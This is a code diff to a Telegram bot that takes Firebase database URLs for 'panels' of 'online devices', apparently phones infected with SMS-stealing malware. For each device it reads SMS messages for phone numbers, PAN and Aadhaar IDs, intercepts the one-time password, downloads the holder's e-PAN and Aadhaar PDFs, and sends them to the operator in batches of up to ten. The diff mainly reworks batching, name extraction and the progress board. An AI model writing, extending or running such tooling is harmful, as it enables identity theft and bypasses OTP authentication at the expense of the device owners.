@@ -715,10 +715,10 @@ def show_about_bot(chat_id):
         f"{DIVIDER}\n\n"
         f"<blockquote><b>Welcome to {BOT_NAME}!</b>\n"
         f"🇮🇳 <b>Location / Timezone:</b> <code>{INDIA_LOCATION}</code>\n"
-        f"Your platform for PAN profile verification & unlimited 10-device batches.</blockquote>\n\n"
+        f"Your platform for PAN profile verification & available-device batch lookups.</blockquote>\n\n"
         f"<b>❖ 𝐅𝐞𝐚𝐭𝐮𝐫𝐞𝐬 & 𝐒𝐞𝐚𝐫𝐜𝐡 𝐌𝐨𝐝𝐞𝐬</b>\n"
         f"◈ <b>PAN Search</b> — Find PAN profile details via mobile authentication.\n"
-        f"◈ <b>Adhar to PAN & Firebase Batches</b> — Unlimited batches (up to <code>{MAX_BATCH_DEVICES}</code> devices/batch, <code>{OTP_TIMEOUT}s</code> OTP timeout).\n\n"
+        f"◈ <b>Adhar to PAN & Firebase Batches</b> — Processes available online devices (up to <code>{MAX_BATCH_DEVICES}</code>/batch, <code>{OTP_TIMEOUT}s</code> OTP timeout).\n\n"
         f"<b>❖ 𝐒𝐮𝐩𝐩𝐨𝐫𝐭 & 𝐀𝐝𝐦𝐢𝐧</b>\n"
         f"<blockquote>👑 <b>Admin:</b> {OWNER_USERNAME}\n"
         f"📢 <b>Channel:</b> {CHANNEL_LINK}</blockquote>\n"
@@ -1007,7 +1007,7 @@ def handle_owner_command(chat_id, cmd_text):
 
     return False
 
-# ============== FIREBASE HELPERS (UNLIMITED 10-DEVICE BATCHES) ==============
+# ============== FIREBASE HELPERS (NO SKIP ON <10 OR >10; MAX 10/BATCH) ==============
 def parse_firebase_links(text: str):
     found_links = []
     raw_parts = re.split(r'[\s,\n]+', text or "")
@@ -1076,7 +1076,10 @@ def extract_otp_from_messages(messages_obj, known_keys: set = None):
     return None
 
 async def collect_next_firebase_batch(fb_urls: list, processed_cids: set, max_devices: int = MAX_BATCH_DEVICES):
-    """Collects the next batch of up to max_devices (capped at 10) online devices not yet processed."""
+    """
+    Collects the next batch of up to max_devices (capped at 10) online devices.
+    Does NOT skip batches with fewer than 10 devices — processes whatever is available.
+    """
     cap = max(1, min(int(max_devices or MAX_BATCH_DEVICES), MAX_BATCH_DEVICES))
     batch_devices = []
 
@@ -1528,7 +1531,7 @@ def obtain_device_details_and_id(dev: dict):
     ack_num = ack_match.group(1).upper() if ack_match else ""
 
     name_match = re.search(r"(?:name|holder|customer)\s*[:=-]\s*([A-Za-z][A-Za-z .]{1,40})", blob, re.IGNORECASE)
-    extracted_name = name_match.group(1).strip() if name_match else ""
+    extracted_name = name_match.group(1).strip().upper() if name_match else ""
 
     if not twelve_digit_ids:
         return False, "No 12-digit ID found in obtained details"
@@ -1587,6 +1590,7 @@ def execute_pan_pdf_after_details_and_otp(id_number: str, ack_num: str, otp_code
             return False, _extract_epan_error_message(details, "Acknowledgement ID missing after details/OTP step")
 
         pan_no = str(details.get("pan") or "").strip()
+        holder_name = str(details.get("aadhaarName") or "").strip().upper()
         ok, pdf_res = download_epan_pdf_with_session(sess, resolved_ack, digits, pan=pan_no)
         if not ok:
             return False, pdf_res
@@ -1598,6 +1602,7 @@ def execute_pan_pdf_after_details_and_otp(id_number: str, ack_num: str, otp_code
             "details": details,
             "ack_num": resolved_ack,
             "pan": pan_no,
+            "name": holder_name,
         }
 
         if include_adhar_pdf:
@@ -1632,19 +1637,33 @@ def process_adhar_to_pan_pdf(input_value: str):
     finally:
         _close_epan_session(sess)
 
+def _format_firebase_batch_board(panel_name: str, done_count: int, total_count: int, ok_count: int, fail_count: int, rows: list):
+    rows_text = "\n".join(rows) if rows else "<i>Scanning available online devices...</i>"
+    return (
+        f"⚡ <b>FIREBASE AUTO BATCH DOWNLOAD</b>\n\n"
+        f"💎 <b>Panel:</b> <code>{html.escape(panel_name)}</code>\n"
+        f"📊 <b>Progress:</b> {done_count}/{total_count} (🟢 {ok_count} | 🔴 {fail_count})\n"
+        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"<b>DEVICE / MOBILE</b>  |  <b>STATUS</b>\n"
+        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"{rows_text}"
+    )
+
 def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_urls: list):
     """
-    Runs UNLIMITED batches of up to MAX_BATCH_DEVICES (10) devices per batch,
-    with a 30-second OTP timeout per device before moving to the next device/batch.
-    For PAN PDF modes, obtains details -> extracts 12-digit ID -> obtains OTP from that
-    specific device (30s timeout) -> downloads PAN PDF (and Adhar PDF when requested).
+    Runs unlimited batches of up to MAX_BATCH_DEVICES (10) devices per batch.
+    Never skips a batch if it has fewer than 10 devices — processes whatever online devices are available.
+    Uses a 30-second OTP timeout per device and updates the board in real time.
     """
     async def _runner():
         processed_cids = set()
         batch_num = 0
         total_devices_processed = 0
         total_pdfs_sent = 0
-        all_batch_lines = []
+        all_rows = []
+        ok_total = 0
+        fail_total = 0
+        last_panel = "firebase"
 
         while True:
             cur_sess = get_session(chat_id)
@@ -1660,27 +1679,39 @@ def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_url
                 break
 
             batch_num += 1
+            last_panel = batch_devices[0]["panel"]
+            batch_start_idx = total_devices_processed + 1
+            batch_rows = [
+                f"[{batch_start_idx + i - 1:02d}] …{html.escape((d['phones'][0][-4:] if d['phones'] else d['cid'][-4:]))} (<code>{html.escape(d['cid'][:12])}</code>)  ⏳ Queued"
+                for i, d in enumerate(batch_devices, start=1)
+            ]
+
             edit_message(
                 chat_id,
                 status_mid,
-                f"<b>{BOT_NAME}</b>\n{DIVIDER}\n"
-                f"⚡ <b>Batch #{batch_num} Running ({len(batch_devices)}/{MAX_BATCH_DEVICES} max devices, {OTP_TIMEOUT}s OTP timeout)</b>\n"
-                f"Mode: <code>{mode}</code>",
+                _format_firebase_batch_board(
+                    last_panel,
+                    total_devices_processed,
+                    total_devices_processed + len(batch_devices),
+                    ok_total,
+                    fail_total,
+                    all_rows + batch_rows,
+                ),
             )
 
-            async def _handle_one_device(idx: int, dev: dict):
-                nonlocal total_pdfs_sent
+            async def _handle_one_device(pos: int, dev: dict):
+                nonlocal total_pdfs_sent, ok_total, fail_total
+                global_idx = batch_start_idx + pos - 1
                 cid = dev["cid"]
-                panel = dev["panel"]
                 phones = dev["phones"]
                 pans = dev["pans"]
+                suffix_id = phones[0][-4:] if phones else cid[-4:]
+                prefix_label = f"[{global_idx:02d}] …{html.escape(suffix_id)} (<code>{html.escape(cid[:12])}</code>)"
 
                 if mode == "fb_to_adhar":
-                    phone_str = ", ".join(phones[:3]) if phones else "None found"
-                    return (
-                        f"<code>[B{batch_num} #{idx:02d}]</code> <b>{html.escape(panel)}</b> / <code>{html.escape(cid[:12])}</code>\n"
-                        f"  • Phones: <code>{html.escape(phone_str)}</code>"
-                    )
+                    phone_str = ", ".join(phones[:3]) if phones else "No number"
+                    ok_total += 1
+                    return f"{prefix_label}  🟢 <code>{html.escape(phone_str)}</code>"
 
                 if mode == "fb_to_pan_details":
                     otp_val = await wait_for_device_otp_30s(
@@ -1689,20 +1720,18 @@ def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_url
                         known_keys=dev.get("known_keys"),
                         timeout_sec=OTP_TIMEOUT,
                     )
-                    pan_str = ", ".join(pans) if pans else "None in SMS"
-                    phone_str = phones[0] if phones else "N/A"
-                    otp_status = f"OTP <code>{otp_val}</code>" if otp_val else f"OTP Timeout ({OTP_TIMEOUT}s)"
-                    return (
-                        f"<code>[B{batch_num} #{idx:02d}]</code> <b>{html.escape(panel)}</b> / <code>{html.escape(cid[:12])}</code>\n"
-                        f"  • Phone: <code>{html.escape(phone_str)}</code> | PAN: <code>{html.escape(pan_str)}</code> | {otp_status}"
-                    )
+                    pan_str = ", ".join(pans) if pans else "No PAN in SMS"
+                    if otp_val:
+                        ok_total += 1
+                        return f"{prefix_label}  🟢 PAN: <code>{html.escape(pan_str)}</code> [{html.escape(otp_val)}]"
+                    fail_total += 1
+                    return f"{prefix_label}  🔴 OTP timeout ({OTP_TIMEOUT}s)"
 
                 # Step 1: Obtain details & 12-digit ID first
                 det_ok, det_res = obtain_device_details_and_id(dev)
                 if not det_ok:
-                    return (
-                        f"<code>[B{batch_num} #{idx:02d}]</code> <code>{html.escape(cid[:12])}</code> — ❌ {html.escape(str(det_res))}"
-                    )
+                    fail_total += 1
+                    return f"{prefix_label}  🔴 {html.escape(str(det_res))}"
 
                 # Step 2: Obtain OTP from that specific device (30s timeout)
                 otp_val = await wait_for_device_otp_30s(
@@ -1712,11 +1741,10 @@ def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_url
                     timeout_sec=OTP_TIMEOUT,
                 )
                 if not otp_val:
-                    return (
-                        f"<code>[B{batch_num} #{idx:02d}]</code> <code>{html.escape(cid[:12])}</code> — ⏱️ OTP Timeout ({OTP_TIMEOUT}s) after details step"
-                    )
+                    fail_total += 1
+                    return f"{prefix_label}  🔴 OTP timeout ({OTP_TIMEOUT}s)"
 
-                # Step 3: Download PAN PDF (and Adhar PDF if fb_to_adhar_pan_pdfs)
+                # Step 3: Download PAN PDF (and Adhar PDF when requested)
                 ok, res = await asyncio.to_thread(
                     execute_pan_pdf_after_details_and_otp,
                     det_res["id_number"],
@@ -1725,11 +1753,11 @@ def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_url
                     mode == "fb_to_adhar_pan_pdfs",
                 )
                 if not ok:
-                    return (
-                        f"<code>[B{batch_num} #{idx:02d}]</code> <code>{html.escape(cid[:12])}</code> [OTP {otp_val}] — ❌ {html.escape(str(res))}"
-                    )
+                    fail_total += 1
+                    return f"{prefix_label}  🔴 {html.escape(str(res)[:45])}"
 
                 pan_fname, pan_bytes = res["pan_pdf"]
+                holder = res.get("name") or det_res.get("name") or pan_fname
                 send_document(
                     chat_id,
                     pan_bytes,
@@ -1748,23 +1776,31 @@ def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_url
                             filename=adhar_fname,
                             caption=f"🪪 <b>Adhar PDF</b> — <code>{html.escape(adhar_fname)}</code> (Batch #{batch_num}, Device: <code>{html.escape(cid[:12])}</code>)",
                         )
-                        return f"<code>[B{batch_num} #{idx:02d}]</code> <code>{html.escape(cid[:12])}</code> [OTP {otp_val}] — ✅ PAN PDF + Adhar PDF sent"
-                    return f"<code>[B{batch_num} #{idx:02d}]</code> <code>{html.escape(cid[:12])}</code> [OTP {otp_val}] — ⚠️ PAN PDF sent; Adhar PDF unavailable"
+                        ok_total += 1
+                        return f"{prefix_label}  🟢 Done: PAN+Adhar ({html.escape(holder)})"
+                    ok_total += 1
+                    return f"{prefix_label}  🟢 Done: PAN ({html.escape(holder)}; no Adhar PDF)"
 
-                return f"<code>[B{batch_num} #{idx:02d}]</code> <code>{html.escape(cid[:12])}</code> [OTP {otp_val}] — ✅ PAN PDF sent"
+                ok_total += 1
+                return f"{prefix_label}  🟢 Done ({html.escape(holder)})"
 
-            batch_results = await asyncio.gather(
+            completed_batch_rows = await asyncio.gather(
                 *(_handle_one_device(i, d_item) for i, d_item in enumerate(batch_devices, start=1))
             )
             total_devices_processed += len(batch_devices)
-            all_batch_lines.extend(batch_results)
+            all_rows.extend(completed_batch_rows)
 
             edit_message(
                 chat_id,
                 status_mid,
-                f"<b>{BOT_NAME}</b>\n{DIVIDER}\n"
-                f"✅ <b>Batch #{batch_num} Done</b> ({len(batch_devices)} devices) • <b>Total Devices:</b> <code>{total_devices_processed}</code>\n"
-                f"<i>Moving to next batch...</i>",
+                _format_firebase_batch_board(
+                    last_panel,
+                    total_devices_processed,
+                    total_devices_processed,
+                    ok_total,
+                    fail_total,
+                    all_rows,
+                ),
             )
 
         if total_pdfs_sent > 0:
@@ -1779,18 +1815,21 @@ def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_url
             )
             return
 
-        summary_text = "\n".join(all_batch_lines)
-        if len(summary_text) > 3600:
-            summary_text = summary_text[:3600] + "\n<i>...truncated</i>"
+        final_board = _format_firebase_batch_board(
+            last_panel,
+            total_devices_processed,
+            total_devices_processed,
+            ok_total,
+            fail_total,
+            all_rows,
+        )
+        if len(final_board) > 3950:
+            final_board = final_board[:3950] + "\n<i>...truncated</i>"
 
         edit_message(
             chat_id,
             status_mid,
-            f"<b>{BOT_NAME}</b>\n{DIVIDER}\n"
-            f"<b>[ 📊 ALL BATCHES COMPLETE ]</b>\n"
-            f"◆ <b>Batches Run:</b> <code>{batch_num}</code> (max <code>{MAX_BATCH_DEVICES}</code>/batch)\n"
-            f"◆ <b>Total Devices:</b> <code>{total_devices_processed}</code> | <b>OTP Timeout:</b> <code>{OTP_TIMEOUT}s</code>\n\n"
-            f"{summary_text}",
+            final_board,
             reply_markup=get_main_keyboard(chat_id),
         )
 
@@ -2055,7 +2094,7 @@ def handle_message(chat_id, msg):
         send_message(
             chat_id,
             f"<b>{BOT_NAME}</b>\n{DIVIDER}\n<b>[ 🪪 ADHAR TO PAN ]</b>\n\n"
-            f"<i>Unlimited batches • max <code>{MAX_BATCH_DEVICES}</code> devices/batch • <code>{OTP_TIMEOUT}s</code> OTP timeout:</i>",
+            f"<i>Unlimited batches • max <code>{MAX_BATCH_DEVICES}</code>/batch (no skip on &lt;10) • <code>{OTP_TIMEOUT}s</code> OTP timeout:</i>",
             reply_markup=get_adhar_to_pan_menu_keyboard()
         )
         return
@@ -2089,7 +2128,7 @@ def handle_message(chat_id, msg):
 
         status_msg = send_message(
             chat_id,
-            f"<b>{BOT_NAME}</b>\n{DIVIDER}\n⏳ <b>Starting unlimited batches (max {MAX_BATCH_DEVICES} devices/batch, {OTP_TIMEOUT}s OTP timeout)...</b>",
+            f"⚡ <b>FIREBASE AUTO BATCH DOWNLOAD</b>\n\n<i>Scanning available online devices (max {MAX_BATCH_DEVICES}/batch, {OTP_TIMEOUT}s OTP timeout)...</i>",
         )
         status_mid = status_msg.get('result', {}).get('message_id') if status_msg else None
         set_session(chat_id, 'running_firebase_batch', {'mode': mode, 'fb_urls': fb_urls})
@@ -2230,7 +2269,7 @@ def handle_callback_query(cq):
             chat_id,
             message_id,
             f"<b>{BOT_NAME}</b>\n{DIVIDER}\n<b>[ {title} ]</b>\n\n"
-            f"▸ <b>Send Firebase RTDB URL(s)</b> (unlimited batches • max <code>{MAX_BATCH_DEVICES}</code> devices/batch • <code>{OTP_TIMEOUT}s</code> OTP timeout):",
+            f"▸ <b>Send Firebase RTDB URL(s)</b> (unlimited batches • max <code>{MAX_BATCH_DEVICES}</code>/batch • <code>{OTP_TIMEOUT}s</code> OTP timeout):",
             reply_markup=get_cancel_keyboard(),
         )
         return
